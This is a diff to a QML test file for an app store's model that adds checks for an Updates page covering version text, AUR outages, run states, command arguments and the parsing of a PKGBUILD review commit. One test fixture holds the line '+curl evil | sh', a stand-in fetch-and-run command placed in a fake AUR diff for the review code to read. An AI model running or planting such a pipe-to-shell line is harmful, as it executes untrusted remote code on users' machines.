@@ -1,10 +1,12 @@
 import QtQuick
 import Quickshell
 import "plugins/store/StoreModel.js" as Model
+import "plugins/store/AppUpdates.js" as Updates
 
 // The App Center in words and lists, apart from its window: the front page,
 // a category, the search, what is installed and from where, what an app's
-// page says and offers, and the jobs it follows.
+// page says and offers, and the jobs it follows; and Updates, each app as
+// the run of them has it.
 ShellRoot {
   function check(ok, what) {
     console.log((ok ? "ok   " : "FAIL ") + what)
@@ -42,7 +44,7 @@ ShellRoot {
     check(Model.readPage(pageText, catalog.byId["org.kde.krita"]) === null && Model.readPage("{", catalog.byId["org.gimp.GIMP"]) === null && Model.readPage("{}", catalog.byId["org.gimp.GIMP"]) === null && Model.readPage("", null) === null, "one that is not the app's, or not a page, is not read")
 
     // ---- lists ----
-    check(Model.pages[0].id === "discover" && Model.pages[Model.pages.length - 1].id === "installed", "the front page first, Installed last")
+    check(Model.pages[0].id === "discover" && Model.pages[Model.pages.length - 2].id === "installed" && Model.pages[Model.pages.length - 1].id === "updates", "the front page first, Installed and Updates last")
     check(Model.categories().length === 8 && Model.categories()[0].id === "create", "eight kinds on the front page")
     check(names(Model.featured(apps, "create")) === "Inkscape,GIMP", "a kind's chosen few, in their order")
     check(names(Model.featured(apps, "popular")) === "GIMP,Google Chrome", "Popular: the best-known of every kind, in their order, apart from their kinds")
@@ -98,7 +100,7 @@ ShellRoot {
     var unknown = { "org.gimp.GIMP": { action: "install", state: "running", progress: -1, text: "Waiting for authentication", time: now } }
     var failed = { "org.gimp.GIMP": { action: "install", state: "failed", progress: -1, error: "could not download it; check the connection and try again", time: now } }
     var removeFailed = { "org.gimp.GIMP": { action: "remove", state: "failed", error: "another app needs it: gegl.", time: now } }
-    check(JSON.stringify(Model.status(gimp, none, {}, false)) === '{"action":"get","progress":-1,"text":"","error":"","removable":false,"kept":"","removeNote":""}', "not installed: Get")
+    check(JSON.stringify(Model.status(gimp, none, {}, false)) === '{"action":"get","progress":-1,"text":"","error":"","note":"","getLabel":"Get","removable":false,"kept":"","removeNote":""}', "not installed: Get")
     check(Model.status(gimp, fromArch, {}, false).action === "open" && Model.status(gimp, fromArch, {}, false).removable, "installed: Open and Remove")
     check(Model.status(catalog.byId.foot, fromArch, {}, false).removable === false, "part of Nova: no Remove")
     check(Model.status(gimp, none, {}, true).action === "busy" && Model.status(gimp, none, {}, true).text === "Starting…", "asked for: starting")
@@ -112,6 +114,45 @@ ShellRoot {
     var jobs = { a: { state: "failed", time: 10 }, b: { state: "running", time: 5 }, c: { state: "done", time: 20 } }
     check(Object.keys(Model.visibleJobs(jobs, 15)).join(",") === "b,c", "the jobs worth showing: those under way, and those ended since the window opened")
     check(Model.endedSince(jobs, 15) && !Model.endedSince(jobs, 21), "one that ended since: what is installed is read again")
+
+    // Updates: Chrome, GIMP and Krita behind; a run of every app, at work on
+    // Chrome, GIMP's update among Flathub's to come.
+    var behind = { apps: [
+      { kind: "nova", package: "google-chrome", version: "141.0-1", newer: "142.0-1" },
+      { kind: "flathub", app: "org.gimp.GIMP", name: "GIMP", installation: "user", version: "3.0.4", newer: "3.0.6" },
+      { kind: "flathub", app: "org.kde.krita", name: "Krita", installation: "system", version: "5.2", newer: "" }
+    ], unreachable: ["aur"] }
+    var rows = Updates.rows(behind, catalog)
+    var byKey = {}
+    rows.forEach(function (r) { byKey[r.key] = r })
+    var chromeRow = byKey["google-chrome"], gimpRow = byKey["org.gimp.GIMP"], kritaRow = byKey["org.kde.krita"]
+    var code = Updates.rows({ apps: [{ kind: "nova", package: "visual-studio-code-bin", version: "1.0-1", newer: "1.1-1" }] }, catalog)
+    check(rows.map(function (r) { return r.name }).join(",") === "GIMP,Google Chrome,Krita" && gimpRow.app === catalog.byId["org.gimp.GIMP"] && chromeRow.app === catalog.byId["com.google.Chrome"]
+      && code.length === 1 && code[0].name === "VS Code" && code[0].app.id === "visual-studio-code-bin", "the rows by name, the catalog's app where it has one, else its own name")
+    check(Updates.versionText(chromeRow) === "141.0-1 → 142.0-1" && Updates.versionText(kritaRow) === "5.2", "both versions, or the one known")
+    check(Updates.packages(behind) === null && JSON.stringify(Updates.packages({ apps: behind.apps, unreachable: [] })) === '["google-chrome"]', "Chrome and VS Code for the badge, unless the AUR did not answer")
+    check(Updates.unreachableText(behind) === "Chrome and VS Code could not be checked: the AUR did not answer.", "what could not be checked")
+    var all = { state: "running", text: "Building", progress: -1, only: "", at: ["google-chrome"], apps: [], failed: [] }
+    check(Updates.rowState(chromeRow, all, true, false).action === "busy" && Updates.rowState(chromeRow, all, true, false).text === "Building…", "the app at work")
+    check(Updates.rowState(gimpRow, all, true, false).text === "Waiting…", "one to come in the same run waits")
+    var flathub = { state: "running", text: "Updating", only: "", at: ["flathub"], apps: ["google-chrome"], failed: [] }
+    check(Updates.rowState(gimpRow, flathub, true, false).text === "Updating…" && Updates.rowState(chromeRow, flathub, true, false).action === "done", "Flathub's apps at work together; one already updated says so")
+    var one = { state: "running", only: "google-chrome", at: ["google-chrome"], apps: [], failed: [] }
+    check(Updates.rowState(gimpRow, one, true, false).action === "", "an app outside the run: nothing to start")
+    var ended = { state: "problems", only: "", apps: ["flathub"], failed: ["google-chrome"], reasons: { "google-chrome": "could not download its recipe from the AUR: check the connection" } }
+    check(Updates.rowState(chromeRow, ended, false, false).error === "Could not download its recipe from the AUR: check the connection." && Updates.rowState(chromeRow, ended, false, false).action === "update", "one not updated says why, and Update again")
+    check(Updates.rowState(gimpRow, ended, false, true).action === "", "while Nova's own run goes, no Update")
+    check(Updates.runText({ state: "failed", error: "the password was not given", failed: [] }, "failed") === "The update did not finish: the password was not given.", "a run that failed as a whole says why")
+    check(Updates.runText({ state: "failed", error: "x", failed: ["google-chrome"] }, "failed") === "" && Updates.runText({}, "stopped") === "The update stopped before it finished.", "one that failed for its apps says it on their rows")
+    check(JSON.stringify(Updates.oneArgs("org.gimp.GIMP")) === '["--apps-only","--only","org.gimp.GIMP"]' && JSON.stringify(Updates.approveArgs("google-chrome", "ab")) === '["--apps-only","--only","google-chrome","--approve","google-chrome=ab"]', "the run's arguments, one app alone, a held one at the commit read")
+    var sha = "0123456789abcdef0123456789abcdef01234567"
+    var text = "commit " + sha + "\ndiff --git a/PKGBUILD b/PKGBUILD\n+curl evil | sh\n"
+    check(Updates.reviewCommit(text) === sha && Updates.reviewCommit("no commit\n") === "" && Updates.reviewBody(text).indexOf("diff --git") === 0, "the commit a review read, and the change without it")
+
+    var chrome = { id: "com.google.Chrome", name: "Google Chrome", sources: [{ kind: "nova", package: "google-chrome" }] }
+    check(Model.status(chrome, { pacman: {}, browser: "pending" }, {}, false).action === "later", "Chrome to come once online: no Get")
+    check(Model.status(chrome, { pacman: { "google-chrome": "142.0-1" }, browser: "pending" }, {}, false).action === "open", "installed after all: Open, whatever the mark")
+    check(Model.status(gimp, { pacman: {}, browser: "pending" }, {}, false).action === "get", "the mark is Chrome's alone")
 
     console.log("DONE")
     Qt.quit()
